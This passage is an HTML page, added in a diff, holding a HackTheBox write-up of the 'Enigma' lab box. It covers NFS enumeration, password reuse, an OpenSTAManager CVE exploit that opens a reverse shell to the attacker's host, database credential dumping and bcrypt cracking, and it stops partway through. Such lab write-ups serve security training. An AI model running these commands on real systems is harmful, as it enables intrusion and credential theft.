@@ -1,0 +1,649 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>HTB Enigma — Rooted | C1PH3R5T0RM</title>
+<meta name="description" content="Enigma writeup: NFS onboarding leak → credential reuse → OpenSTAManager CVE-2025-69212 → bcrypt crack → OliveTin command injection → root. By C1PH3R5T0RM, affiliated with SudoC4T.">
+<meta property="og:title" content="HTB Enigma — Rooted | C1PH3R5T0RM">
+<meta property="og:description" content="S11W6 easy box: NFS → reuse → CVE-2025-69212 → john → OliveTin eval → root. Full kill-chain, debug log, opsec &amp; takeaways.">
+<meta property="og:type" content="article">
+<meta property="og:site_name" content="C1PH3R5T0RM // SudoC4T">
+<meta property="og:url" content="https://c1ph3r5t0rm.example/enigma">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 64 64'%3E%3Crect width='64' height='64' rx='12' fill='%2305070a'/%3E%3Ctext x='8' y='44' font-family='monospace' font-size='30' fill='%2339ff14'%3E%3E_%3C/text%3E%3C/svg%3E">
+<style>
+:root{
+  --bg:#04060a; --panel:#0a0f16; --panel2:#070b11; --line:#16202e;
+  --txt:#b9c7d6; --mut:#5d7086;
+  --cyan:#00e5ff; --green:#39ff14; --amber:#ffb000; --mag:#ff00d0;
+  --red:#ff3b3b; --gold:#ffd400; --orange:#ff9d3b; --purple:#bd93f9;
+  --mono:'JetBrains Mono','Fira Code','Cascadia Code','Courier New',monospace;
+}
+*{box-sizing:border-box;margin:0;padding:0}
+html{scroll-behavior:smooth}
+body{background:var(--bg);color:var(--txt);font-family:var(--mono);font-size:14px;line-height:1.65;overflow-x:hidden}
+a{color:var(--cyan);text-decoration:none}
+::selection{background:rgba(0,229,255,.25)}
+#rain{position:fixed;inset:0;z-index:-3;opacity:.15;pointer-events:none}
+.aurora{position:fixed;inset:-20%;z-index:-4;pointer-events:none;filter:blur(70px);opacity:.22;
+  background:
+   radial-gradient(38% 42% at 18% 22%, rgba(0,229,255,.55), transparent 60%),
+   radial-gradient(34% 40% at 82% 30%, rgba(255,0,208,.40), transparent 60%),
+   radial-gradient(40% 46% at 50% 85%, rgba(57,255,20,.35), transparent 62%);
+  animation:aur 26s ease-in-out infinite alternate}
+@keyframes aur{0%{transform:translate3d(-3%,-2%,0) scale(1)}100%{transform:translate3d(3%,3%,0) scale(1.12)}}
+.grain{position:fixed;inset:0;z-index:-2;pointer-events:none;opacity:.05;
+  background-image:url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='140' height='140'%3E%3Cfilter id='n'%3E%3CfeTurbulence type='fractalNoise' baseFrequency='0.9' numOctaves='2'/%3E%3C/filter%3E%3Crect width='140' height='140' filter='url(%23n)' opacity='0.6'/%3E%3C/svg%3E")}
+.crt{position:fixed;inset:0;z-index:9998;pointer-events:none;
+  background:repeating-linear-gradient(0deg,rgba(0,0,0,.17) 0 1px,transparent 1px 3px);mix-blend-mode:multiply}
+.crt::after{content:"";position:absolute;inset:0;
+  background:radial-gradient(ellipse at center,transparent 55%,rgba(0,0,0,.55) 100%);
+  animation:flick 6s infinite}
+@keyframes flick{0%,100%{opacity:.9}50%{opacity:.72}52%{opacity:.95}}
+body.noflick .crt::after{animation:none}
+body.noglow .glitch,body.noglow .hex,body.noglow .badge,body.noglow .rail a.on{text-shadow:none!important;box-shadow:none!important}
+#prog{position:fixed;top:0;left:0;height:3px;width:0;z-index:10000;
+  background:linear-gradient(90deg,var(--cyan),var(--green),var(--gold),var(--red));box-shadow:0 0 10px rgba(0,229,255,.6)}
+nav{position:fixed;top:3px;left:0;right:0;z-index:9990;height:50px;display:flex;align-items:center;gap:16px;
+  padding:0 16px;background:rgba(4,6,10,.82);backdrop-filter:blur(8px);border-bottom:1px solid var(--line)}
+nav .brand{color:var(--green);font-weight:800;letter-spacing:2px;font-size:13px;white-space:nowrap}
+nav .brand b{color:var(--cyan)}
+nav ul{display:flex;gap:2px;list-style:none;margin-left:auto;overflow-x:auto;scrollbar-width:none}
+nav ul::-webkit-scrollbar{display:none}
+nav ul a{display:block;padding:6px 9px;font-size:11px;letter-spacing:1px;color:var(--mut);border-radius:4px;white-space:nowrap}
+nav ul a.on{color:var(--green);background:rgba(57,255,20,.08);box-shadow:inset 0 -2px 0 var(--green)}
+nav .nbtn{background:transparent;border:1px solid var(--line);color:var(--mut);font-family:var(--mono);font-size:11px;
+  padding:5px 10px;border-radius:4px;cursor:pointer;white-space:nowrap}
+nav .nbtn:hover{color:var(--green);border-color:var(--green)}
+@media(max-width:900px){nav ul{display:none}}
+.skip{position:absolute;left:-999px;top:0;background:var(--green);color:#000;padding:8px 14px;z-index:10001;font-weight:700}
+.skip:focus{left:8px;top:8px}
+.wrap{max-width:1180px;margin:0 auto;padding:80px 20px 90px;position:relative;z-index:1}
+.layout{display:grid;grid-template-columns:225px minmax(0,1fr);gap:30px}
+@media(max-width:1199px){.layout{grid-template-columns:1fr}.rail{display:none!important}}
+.rail{position:sticky;top:70px;align-self:start;max-height:calc(100vh - 100px);overflow:auto;
+  border:1px solid var(--line);border-radius:8px;background:var(--panel);padding:14px 12px}
+.rail h3{font-size:10px;letter-spacing:3px;color:var(--mut);margin-bottom:10px}
+.rail ol{list-style:none}
+.rail a{display:flex;gap:9px;padding:6px 8px;border-radius:4px;font-size:11.5px;color:var(--mut);border-left:2px solid transparent}
+.rail a i{font-style:normal;color:var(--cyan);min-width:34px}
+.rail a.on{color:var(--green);border-left-color:var(--green);background:rgba(57,255,20,.06);text-shadow:0 0 8px rgba(57,255,20,.5)}
+.hero{grid-column:1/-1;text-align:center;padding:26px 8px 8px}
+pre.ascii{font-size:clamp(6px,1.5vw,12px);line-height:1.15;color:var(--cyan);display:inline-block;text-align:left;
+  text-shadow:0 0 14px rgba(0,229,255,.45);max-width:100%;overflow-x:auto}
+.badge{display:inline-block;border:1px solid var(--green);color:var(--green);font-size:11px;letter-spacing:3px;
+  padding:4px 14px;border-radius:3px;margin:14px 0 10px;box-shadow:0 0 12px rgba(57,255,20,.25)}
+.glitch{position:relative;font-size:clamp(34px,7vw,66px);font-weight:800;letter-spacing:5px;color:#fff;
+  text-shadow:0 0 18px rgba(0,229,255,.5)}
+.glitch::before,.glitch::after{content:attr(data-t);position:absolute;left:0;top:0;width:100%;overflow:hidden}
+.glitch::before{color:var(--red);animation:g1 2.4s infinite linear alternate-reverse;clip-path:inset(0 0 62% 0)}
+.glitch::after{color:var(--cyan);animation:g2 3.1s infinite linear alternate-reverse;clip-path:inset(62% 0 0 0)}
+@keyframes g1{0%{transform:translate(2px,-1px)}50%{transform:translate(-2px,1px)}100%{transform:translate(1px,0)}}
+@keyframes g2{0%{transform:translate(-2px,1px)}50%{transform:translate(2px,-1px)}100%{transform:translate(-1px,0)}}
+.tagline{min-height:26px;color:var(--green);font-size:13.5px;margin-top:12px;letter-spacing:1px}
+.caret{display:inline-block;width:9px;height:15px;background:var(--green);vertical-align:-2px;animation:blink 1s steps(1) infinite;margin-left:2px}
+@keyframes blink{50%{opacity:0}}
+.meta{display:flex;flex-wrap:wrap;gap:10px 26px;justify-content:center;margin-top:16px;font-size:12px;color:var(--mut)}
+.meta b{color:var(--gold)}
+.pwn{margin:22px auto 0;max-width:520px}
+.pwn .lbl{display:flex;justify-content:space-between;font-size:11px;color:var(--mut);letter-spacing:2px;margin-bottom:6px}
+.pwn .lbl b{color:var(--gold)}
+.pwn .track{height:14px;border:1px solid var(--line);background:var(--panel2);border-radius:2px;overflow:hidden;position:relative}
+.pwn .fill{height:100%;width:0;background:linear-gradient(90deg,var(--green),var(--cyan),var(--gold),var(--red));
+  box-shadow:0 0 14px rgba(0,229,255,.5);transition:width 2.4s cubic-bezier(.2,.8,.2,1)}
+.pwn .fill::after{content:"";position:absolute;inset:0;background:repeating-linear-gradient(90deg,transparent 0 8px,rgba(0,0,0,.28) 8px 10px)}
+section{margin:56px 0;scroll-margin-top:70px}
+.phase{display:flex;align-items:center;gap:12px;flex-wrap:wrap;border-bottom:1px solid var(--line);padding-bottom:10px;margin-bottom:20px}
+.hex{font-weight:800;font-size:12.5px;padding:3px 10px;border-radius:3px;color:#000}
+.phase h2{font-size:20px;color:#fff;letter-spacing:1px}
+.phase small{color:var(--mut);font-size:11px;letter-spacing:2px;width:100%;margin-top:2px}
+.pill{font-size:10px;letter-spacing:1px;border:1px solid var(--purple);color:var(--purple);border-radius:20px;padding:2px 10px}
+.c-cy .hex{background:var(--cyan);box-shadow:0 0 10px rgba(0,229,255,.5)}
+.c-gr .hex{background:var(--green);box-shadow:0 0 10px rgba(57,255,20,.5)}
+.c-am .hex{background:var(--amber);box-shadow:0 0 10px rgba(255,176,0,.5)}
+.c-mg .hex{background:var(--mag);box-shadow:0 0 10px rgba(255,0,208,.5)}
+.c-rd .hex{background:var(--red);box-shadow:0 0 10px rgba(255,59,59,.5)}
+.c-gd .hex{background:var(--gold);box-shadow:0 0 10px rgba(255,212,0,.5)}
+.c-or .hex{background:var(--orange);box-shadow:0 0 10px rgba(255,157,59,.5)}
+.c-pu .hex{background:var(--purple);box-shadow:0 0 10px rgba(189,147,249,.5)}
+p{margin:12px 0}
+p strong,.why b{color:#fff}
+.term{border:1px solid var(--line);border-radius:8px;margin:16px 0;background:var(--panel);overflow:hidden;box-shadow:0 8px 26px rgba(0,0,0,.5)}
+.thead{display:flex;align-items:center;gap:10px;flex-wrap:wrap;padding:8px 12px;background:var(--panel2);border-bottom:1px solid var(--line);font-size:11.5px}
+.dots{display:flex;gap:5px}
+.dots i{width:10px;height:10px;border-radius:50%}
+.dots i:nth-child(1){background:#ff5f56}.dots i:nth-child(2){background:#ffbd2e}.dots i:nth-child(3){background:#27c93f}
+.rbadge{font-size:10px;letter-spacing:1.5px;font-weight:700;padding:2px 8px;border-radius:3px;border:1px solid}
+.term.kali{border-top:2px solid var(--mag)} .term.kali .rbadge{color:var(--mag);border-color:var(--mag)}
+.term.tgt{border-top:2px solid var(--green)} .term.tgt .rbadge{color:var(--green);border-color:var(--green)}
+.term.web{border-top:2px solid var(--cyan)} .term.web .rbadge{color:var(--cyan);border-color:var(--cyan)}
+.prompt{color:var(--mut);margin-left:auto}
+.term.kali .prompt .pc,.term.kali .ln .pc{color:var(--mag)}
+.term.tgt  .prompt .pc,.term.tgt  .ln .pc{color:var(--green)}
+.term.web  .prompt .pc,.term.web  .ln .pc{color:var(--cyan)}
+.tools{display:flex;gap:6px;margin-left:8px}
+.tbody{padding:12px 14px;font-size:13px}
+.ln{display:flex;gap:9px;align-items:flex-start;padding:2.5px 0}
+.ln .pc{user-select:none;font-weight:700}
+.ln code{flex:1;white-space:pre-wrap;word-break:break-word;color:#e8f1fb;font-family:inherit}
+.ln.o code{color:var(--green)} .ln.o.warn code{color:var(--amber)} .ln.o.err code{color:var(--red)} .ln.o.dim code{color:var(--mut)}
+.ln.cmt code{color:#54677c;font-style:italic}
+.cpy{background:transparent;border:1px solid var(--line);color:var(--mut);font-family:var(--mono);font-size:10px;
+  padding:2px 8px;border-radius:3px;cursor:pointer;flex:none;margin-top:1px}
+.cpy:hover{color:var(--green);border-color:var(--green)}
+.cpy.ok{background:var(--green);color:#000;border-color:var(--green)}
+.cpy.err{background:var(--red);color:#fff;border-color:var(--red)}
+pre.src{padding:14px 16px;overflow-x:auto;font-size:12.5px;line-height:1.6;color:#d9e4f0;white-space:pre}
+@media(max-width:640px){.pc{display:none}}
+.why{border:1px dashed var(--purple);background:rgba(189,147,249,.05);border-radius:6px;padding:12px 16px;margin:14px 0;font-size:13px}
+.why .h{color:var(--purple);font-weight:700;letter-spacing:2px;font-size:11px;display:block;margin-bottom:6px}
+.note{border-left:3px solid var(--cyan);background:var(--panel);padding:10px 14px;margin:14px 0;font-size:13px;border-radius:0 6px 6px 0}
+.note.w{border-color:var(--amber)} .note.d{border-color:var(--red)} .note.g{border-color:var(--green)}
+.note .t{font-weight:700;letter-spacing:1px;display:block;margin-bottom:4px;color:var(--cyan)}
+.note.w .t{color:var(--amber)} .note.d .t{color:var(--red)} .note.g .t{color:var(--green)}
+.flagbox{border:1px solid var(--green);background:rgba(57,255,20,.05);border-radius:8px;padding:14px 16px;margin:16px 0;position:relative}
+.flagbox.root{border-color:var(--gold);background:rgba(255,212,0,.05)}
+.flagbox .fl{font-size:11px;letter-spacing:2px;color:var(--green);margin-bottom:8px}
+.flagbox.root .fl{color:var(--gold)}
+.redact{background:#fff;color:#101318;padding:3px 10px;border-radius:3px;font-weight:800;letter-spacing:3px;font-size:13px}
+.stamp{position:absolute;right:14px;top:12px;font-size:10px;letter-spacing:2px;color:var(--red);border:1px solid var(--red);padding:2px 7px;border-radius:3px;transform:rotate(4deg);opacity:.85}
+.notice{font-size:11.5px;color:var(--mut);border:1px solid var(--line);border-radius:6px;padding:8px 12px;margin:10px 0}
+.ecard{border:1px solid var(--line);border-left:3px solid var(--orange);background:var(--panel);border-radius:6px;padding:12px 14px;margin:12px 0}
+.ecard .eid{display:inline-block;background:var(--orange);color:#000;font-weight:800;font-size:11px;padding:2px 8px;border-radius:3px;margin-bottom:8px}
+.ecard .estr{display:block;background:#160a0a;border:1px solid rgba(255,59,59,.35);color:var(--red);padding:8px 10px;border-radius:4px;font-size:12.5px;white-space:pre-wrap;word-break:break-word;margin-bottom:8px}
+.ecard .efix{color:var(--green);font-weight:700;font-size:12.5px}
+ol.tk{list-style:none;counter-reset:tk;margin:14px 0}
+ol.tk li{counter-increment:tk;position:relative;padding:10px 0 10px 46px;border-bottom:1px solid var(--line)}
+ol.tk li::before{content:counter(tk,decimal-leading-zero);position:absolute;left:0;top:10px;background:var(--gold);color:#000;
+  font-weight:800;font-size:11px;padding:2px 8px;border-radius:3px;box-shadow:0 0 10px rgba(255,212,0,.45)}
+ol.tk b{color:#fff}
+ul.scope{list-style:none;margin:12px 0}
+ul.scope li{padding:6px 0 6px 24px;position:relative}
+ul.scope li::before{content:"▸";position:absolute;left:4px;color:var(--cyan)}
+.reveal{opacity:0;transform:translateY(18px);transition:opacity .6s ease,transform .6s ease}
+.reveal.in{opacity:1;transform:none}
+#fx{position:fixed;left:14px;bottom:14px;z-index:9999;width:230px;border:1px solid var(--line);border-radius:8px;
+  background:rgba(7,11,17,.94);backdrop-filter:blur(6px);font-size:11.5px}
+#fx header{display:flex;justify-content:space-between;align-items:center;padding:8px 10px;border-bottom:1px solid var(--line);
+  color:var(--cyan);letter-spacing:2px;font-weight:700;cursor:pointer}
+#fx .body{padding:10px}
+#fx.closed .body{display:none}
+#fx label{display:flex;justify-content:space-between;align-items:center;gap:8px;margin:7px 0;color:var(--mut)}
+#fx input[type=range]{width:110px;accent-color:var(--green)}
+#fx input[type=checkbox]{accent-color:var(--green)}
+#top{position:fixed;right:14px;bottom:14px;z-index:9999;width:44px;height:44px;border-radius:50%;border:1px solid var(--green);
+  background:rgba(7,11,17,.9);color:var(--green);font-size:18px;cursor:pointer;display:none;box-shadow:0 0 14px rgba(57,255,20,.35)}
+#top.show{display:block}
+footer{border-top:1px solid var(--line);margin-top:70px;padding-top:28px;text-align:center;color:var(--mut);font-size:12px}
+footer pre{color:var(--green);font-size:10px;line-height:1.2;display:inline-block;text-align:left;margin-bottom:14px}
+footer b{color:var(--green)} footer .cy{color:var(--cyan)}
+@media (prefers-reduced-motion: reduce){
+  *{animation:none!important;transition:none!important;scroll-behavior:auto!important}
+  .reveal{opacity:1!important;transform:none!important}
+}
+</style>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<div class="aurora"></div>
+<canvas id="rain"></canvas>
+<div class="grain"></div>
+<div class="crt" id="crt"></div>
+<div id="prog"></div>
+
+<nav aria-label="Kill-chain navigation">
+  <span class="brand">&gt;_ C1PH3R5T0RM<b>::ENIGMA</b></span>
+  <ul id="spy">
+    <li><a href="#s00" data-spy="s00">0x00 WIRE</a></li>
+    <li><a href="#s01" data-spy="s01">0x01 RECON</a></li>
+    <li><a href="#s02" data-spy="s02">0x02 REUSE</a></li>
+    <li><a href="#s03" data-spy="s03">0x03 RCE</a></li>
+    <li><a href="#s04" data-spy="s04">0x04 CRACK</a></li>
+    <li><a href="#s05" data-spy="s05">0x05 ROOT</a></li>
+    <li><a href="#sE7" data-spy="sE7">0xE7 DEBUG</a></li>
+    <li><a href="#s0P" data-spy="s0P">0x0P OPSEC</a></li>
+    <li><a href="#sFF" data-spy="sFF">0xFF INTEL</a></li>
+  </ul>
+  <button class="nbtn" id="fxbtn" title="FX calibration">⚙ FX</button>
+  <button class="nbtn" id="dlhtml" title="Download offline copy">⬇ HTML</button>
+</nav>
+
+<div class="wrap">
+<div class="hero">
+<pre class="ascii">███████╗███╗   ██╗██╗ ██████╗ ███╗   ███╗ █████╗
+██╔════╝████╗  ██║██║██╔════╝ ████╗ ████║██╔══██╗
+█████╗  ██╔██╗ ██║██║██║  ███╗██╔████╔██║███████║
+██╔══╝  ██║╚██╗██║██║██║   ██║██║╚██╔╝██║██╔══██║
+███████╗██║ ╚████║██║╚██████╔╝██║ ╚═╝ ██║██║  ██║
+╚══════╝╚═╝  ╚═══╝╚═╝ ╚═════╝ ╚═╝     ╚═╝╚═╝  ╚═╝
+                [ R O O T E D ]</pre>
+  <div class="badge">// HTB · S11W6 · EASY · OWNED</div>
+  <h1 class="glitch" data-t="ENIGMA">ENIGMA</h1>
+  <div class="tagline"><span id="tw"></span><span class="caret"></span></div>
+  <div class="meta">
+    <span>OPERATOR <b>C1PH3R5T0RM</b></span><span>AFFIL <b>SudoC4T</b></span>
+    <span>CHAIN <b>NFS → REUSE → CVE → CRACK → OLIVETIN</b></span>
+    <span>TARGET <b>10.129.239.191</b></span><span>DATE <b>17 DEC 2026</b></span>
+  </div>
+  <div class="pwn" id="pwnwrap">
+    <div class="lbl"><span>SYSTEM PWNAGE</span><span><b id="pct">0</b>%</span></div>
+    <div class="track"><div class="fill" id="fill"></div></div>
+  </div>
+</div>
+
+<div class="layout">
+<aside class="rail" aria-label="Kill-chain index">
+  <h3>KILL-CHAIN INDEX</h3>
+  <ol>
+    <li><a href="#s00" data-spy="s00"><i>0x00</i>WIRE UP</a></li>
+    <li><a href="#s01" data-spy="s01"><i>0x01</i>RECON + NFS</a></li>
+    <li><a href="#s02" data-spy="s02"><i>0x02</i>CRED REUSE</a></li>
+    <li><a href="#s03" data-spy="s03"><i>0x03</i>CVE RCE</a></li>
+    <li><a href="#s04" data-spy="s04"><i>0x04</i>CRACK → haris</a></li>
+    <li><a href="#s05" data-spy="s05"><i>0x05</i>OLIVETIN ROOT</a></li>
+    <li><a href="#sE7" data-spy="sE7"><i>0xE7</i>DEBUG LOG</a></li>
+    <li><a href="#s0P" data-spy="s0P"><i>0x0P</i>OPSEC</a></li>
+    <li><a href="#sFF" data-spy="sFF"><i>0xFF</i>INTEL</a></li>
+  </ol>
+</aside>
+
+<main id="main">
+
+<section id="s00" class="c-cy reveal">
+  <div class="phase"><span class="hex">0x00</span><h2>WIRE UP</h2><small>THREE VHOSTS, ONE SHARE, ONE VPN IP</small></div>
+  <p>Enigma splits across three hostnames — the portal, the mail server, and the support app. Pin them all, then export the two variables every listener and transfer depends on.</p>
+  <div class="term kali">
+    <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="rbadge">ATTACK BOX</span><span class="prompt"><span class="pc">$</span> smey@kali:~/HTB/Enigma</span></div>
+    <div class="tbody">
+      <div class="ln"><span class="pc">$</span><code>echo '10.129.239.191 enigma.htb mail001.enigma.htb support_001.enigma.htb' | sudo tee -a /etc/hosts</code><button class="cpy">COPY</button></div>
+      <div class="ln"><span class="pc">$</span><code>export TARGET=10.129.239.191</code><button class="cpy">COPY</button></div>
+      <div class="ln"><span class="pc">$</span><code>export LHOST=$(ip -4 addr show tun0 | grep -oP '(?&lt;=inet\s)\d+(\.\d+){3}')</code><button class="cpy">COPY</button></div>
+      <div class="ln"><span class="pc">$</span><code>echo $LHOST</code><button class="cpy">COPY</button></div>
+      <div class="ln o dim"><code>10.10.15.147   ← tun0, NOT eth0</code></div>
+    </div>
+  </div>
+  <div class="why"><span class="h">💡 WHY IT WORKS</span>nginx and Dovecot route by <b>Host/SNI</b>; the support portal only resolves via its own vhost. <b>LHOST</b> feeds the reverse-shell listener and the PoC arguments. Export once, reference everywhere.</div>
+</section>
+
+<section id="s01" class="c-gr reveal">
+  <div class="phase"><span class="hex">0x01</span><h2>RECON + NFS</h2><small>THE ONBOARDING PDF IS THE PASSWORD POLICY</small></div>
+  <p>Ports 22/80 plus a full mail stack — and <strong>rpcbind/NFS with a world-readable export</strong>. That export is the whole opening move.</p>
+  <div class="term kali">
+    <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="rbadge">ATTACK BOX</span><span class="prompt"><span class="pc">$</span> smey@kali:~/HTB/Enigma</span></div>
+    <div class="tbody">
+      <div class="ln"><span class="pc">$</span><code>nmap -p- -T4 --min-rate 5000 -Pn -n -oN allports.nmap $TARGET</code><button class="cpy">COPY</button></div>
+      <div class="ln"><span class="pc">$</span><code>nmap -p 22,80,110,111,143,993,995,2049 -sCV -oN targeted.nmap $TARGET</code><button class="cpy">COPY</button></div>
+      <div class="ln o"><code>22 OpenSSH 9.6p1 · 80 nginx 1.24.0 → enigma.htb · 110/143/993/995 Dovecot · 111/2049 rpcbind/NFS</code></div>
+      <div class="ln"><span class="pc">$</span><code>showmount -e $TARGET</code><button class="cpy">COPY</button></div>
+      <div class="ln o warn"><code>Export list: /srv/nfs/onboarding *   ← world-readable</code></div>
+      <div class="ln"><span class="pc">$</span><code>sudo mkdir -p /mnt/enigma &amp;&amp; sudo mount -t nfs -o vers=3,nolock $TARGET:/srv/nfs/onboarding /mnt/enigma</code><button class="cpy">COPY</button></div>
+      <div class="ln"><span class="pc">$</span><code>ls -la /mnt/enigma &amp;&amp; pdftotext /mnt/enigma/New_Employee_Access.pdf - | grep -iA2 'url\|username\|password'</code><button class="cpy">COPY</button></div>
+      <div class="ln o"><code>URL: http://mail001.enigma.htb · Username: kevin · Password: Enigma2024!</code></div>
+    </div>
+  </div>
+  <div class="why"><span class="h">💡 WHY IT WORKS</span>An NFS export with <b>*</b> access is a public file drop. The "onboarding" PDF ships a <b>temporary corporate password</b> — which, as the next phase proves, is anything but temporary.</div>
+  <div class="note w"><span class="t">⚠ GOTCHA</span>This export negotiates poorly with modern defaults — mount with <strong>-o vers=3,nolock</strong> or the mount hangs/fails and you'll blame the target instead of the protocol.</div>
+</section>
+
+<section id="s02" class="c-am reveal">
+  <div class="phase"><span class="hex">0x02</span><h2>CREDENTIAL REUSE</h2><span class="pill">ONE PASSWORD, THREE DOORS</span><small>KEVIN → SARAH → SUPPORT PORTAL</small></div>
+  <p>Kevin's mailbox holds a welcome note from Sarah in Accounts. The PDF called the password "temporary corporate" — so reuse is the intended pivot. Sarah's inbox then hands over the support portal credentials.</p>
+  <div class="term web">
+    <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="rbadge">WEB FORM — NOT A SHELL</span><span class="prompt"><span class="pc">▸</span> browser → Roundcube</span></div>
+    <div class="tbody">
+      <div class="ln"><span class="pc">▸</span><code>http://mail001.enigma.htb  →  login kevin / Enigma2024!  →  welcome mail from Sarah (Accounts)</code><button class="cpy">COPY</button></div>
+      <div class="ln"><span class="pc">▸</span><code>http://mail001.enigma.htb  →  login sarah / Enigma2024!  →  REUSE WORKS ✅</code><button class="cpy">COPY</button></div>
+      <div class="ln o"><code>Sarah's inbox → IT Support mail: support_001.enigma.htb · admin · Ne3s4rtars78s</code></div>
+    </div>
+  </div>
+  <div class="term web">
+    <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="rbadge">WEB FORM — NOT A SHELL</span><span class="prompt"><span class="pc">▸</span> browser → support portal</span></div>
+    <div class="tbody">
+      <div class="ln"><span class="pc">▸</span><code>http://support_001.enigma.htb  →  login admin / Ne3s4rtars78s  →  OpenSTAManager 2.9.8 dashboard</code><button class="cpy">COPY</button></div>
+      <div class="ln o dim"><code>2.9.8 ← vulnerable build, confirmed in footer banner</code></div>
+    </div>
+  </div>
+  <div class="why"><span class="h">💡 WHY IT WORKS</span>Credential chaining: the NFS leak authenticates one mailbox, <b>reuse</b> opens the second, and the second mailbox stores a <b>third</b> service's creds in plaintext email. No exploit needed yet — just reading mail like an attacker.</div>
+  <div class="note w"><span class="t">⚠ GOTCHA</span>Read mail <b>bodies</b>, not subject lines — the support credentials live inside Sarah's message text. Skipping the body costs you the entire RCE phase.</div>
+</section>
+
+<section id="s03" class="c-mg reveal">
+  <div class="phase"><span class="hex">0x03</span><h2>RCE</h2><span class="pill">CVE-2025-69212 · P7M filename injection</span><small>AUTHENTICATED OS COMMAND INJECTION → www-data</small></div>
+  <p>OpenSTAManager 2.9.8 extracts uploaded P7M/ZIP archives and passes inner filenames straight into an <strong>openssl shell command</strong> — unsanitized. The public PoC works, but only after you verify the endpoint with <strong>--check -v</strong> (module IDs are hardcoded in blind scripts).</p>
+  <div class="term kali">
+    <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="rbadge">ATTACK BOX</span><span class="prompt"><span class="pc">$</span> smey@kali:~/HTB/Enigma</span></div>
+    <div class="tbody">
+      <div class="ln"><span class="pc">$</span><code>git clone https://github.com/BridgerAlderson/CVE-2025-69212-PoC.git &amp;&amp; cd CVE-2025-69212-PoC</code><button class="cpy">COPY</button></div>
+      <div class="ln"><span class="pc">$</span><code>python3 -m venv venv &amp;&amp; source venv/bin/activate &amp;&amp; pip install requests</code><button class="cpy">COPY</button></div>
+      <div class="ln"><span class="pc">$</span><code>python3 exploit.py -t http://support_001.enigma.htb -u admin -p 'Ne3s4rtars78s' --check -v</code><button class="cpy">COPY</button></div>
+      <div class="ln o"><code>[+] upload endpoint: Module 15/19 · target vulnerable</code></div>
+      <div class="ln"><span class="pc">$</span><code>rlwrap nc -lvnp 4444          # T1 listener</code><button class="cpy">COPY</button></div>
+      <div class="ln"><span class="pc">$</span><code>python3 exploit.py -t http://support_001.enigma.htb -u admin -p 'Ne3s4rtars78s' --reverse-shell $LHOST 4444 --method bash   # T2</code><button class="cpy">COPY</button></div>
+    </div>
+  </div>
+  <div class="term tgt">
+    <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="rbadge">TARGET</span><span class="prompt"><span class="pc">$</span> www-data@enigma:/var/www/html/openstamanager</span></div>
+    <div class="tbody">
+      <div class="ln o dim"><code>connect to [10.10.15.147] from (UNKNOWN) [10.129.239.191]</code></div>
+      <div class="ln"><span class="pc">$</span><code>python3 -c 'import pty; pty.spawn("/bin/bash")'</code><button class="cpy">COPY</button></div>
+      <div class="ln"><span class="pc">$</span><code>export TERM=xterm</code><button class="cpy">COPY</button></div>
+      <div class="ln cmt"><code># Ctrl+Z suspends nc locally; in THAT SAME window: stty raw -echo; fg  (Enter ×2)</code></div>
+    </div>
+  </div>
+  <div class="why"><span class="h">💡 WHY IT WORKS</span>The P7M handler builds a shell string around attacker-controlled <b>filenames</b> — classic injection surface. Authenticated + known CVE + verified endpoint = deterministic www-data shell. The venv sidesteps Kali's externally-managed pip.</div>
+  <div class="note w"><span class="t">⚠ GOTCHA</span>Fire <strong>--check -v</strong> first. Blind PoCs hardcode module/plugin IDs; on a mismatched build the upload 404s and you'll debug the wrong layer.</div>
+</section>
+
+<section id="s04" class="c-rd reveal">
+  <div class="phase"><span class="hex">0x04</span><h2>CRACK → haris</h2><span class="pill">bcrypt $2y$10$ → john</span><small>CONFIG FILE → HASHES → USER FLAG</small></div>
+  <p>As www-data, the app config leaks MySQL credentials; the user table leaks bcrypt hashes; rockyou leaks a password.</p>
+  <div class="term tgt">
+    <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="rbadge">TARGET</span><span class="prompt"><span class="pc">$</span> www-data@enigma:/var/www/html/openstamanager</span></div>
+    <div class="tbody">
+      <div class="ln"><span class="pc">$</span><code>cat config.inc.php | grep -E '^\$db_'</code><button class="cpy">COPY</button></div>
+      <div class="ln o"><code>$db_username = 'brollin';  $db_password = 'Fri3nds@9099';  $db_name = 'openstamanager';</code></div>
+      <div class="ln"><span class="pc">$</span><code>mysql -u brollin -p'Fri3nds@9099' -h localhost openstamanager -e 'SELECT username, password FROM zz_users;'</code><button class="cpy">COPY</button></div>
+      <div class="ln o"><code>admin | $2y$10$rTJVUNyGGKPlhw2cFdf5AeDHVMhnIChddcHx2XxVLMQS2KsuSz4Pu</code></div>
+      <div class="ln o"><code>haris | $2y$10$WHf1T79sxjsZongUKT2jGeexTkvihBQyCZeoYXmObiNphrsZDr6eC</code></div>
+    </div>
+  </div>
+  <div class="term kali">
+    <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="rbadge">ATTACK BOX</span><span class="prompt"><span class="pc">$</span> smey@kali:~/HTB/Enigma</span></div>
+    <div class="tbody">
+      <div class="ln"><span class="pc">$</span><code>cat &gt; hashes.txt &lt;&lt; 'EOF'
+$2y$10$rTJVUNyGGKPlhw2cFdf5AeDHVMhnIChddcHx2XxVLMQS2KsuSz4Pu
+$2y$10$WHf1T79sxjsZongUKT2jGeexTkvihBQyCZeoYXmObiNphrsZDr6eC
+EOF</code><button class="cpy">COPY</button></div>
+      <div class="ln"><span class="pc">$</span><code>john --wordlist=/usr/share/wordlists/rockyou.txt hashes.txt</code><button class="cpy">COPY</button></div>
+      <div class="ln o"><code>bestfriends        (haris)</code></div>
+    </div>
+  </div>
+  <div class="term tgt">
+    <div class="thead"><span class="dots"><i></i><i></i><i></i></span><span class="rbadge">TARGET</span><span class="prompt"><span class="pc">$</span> haris@enigma:~</span></div>
+    <div class="tbody">
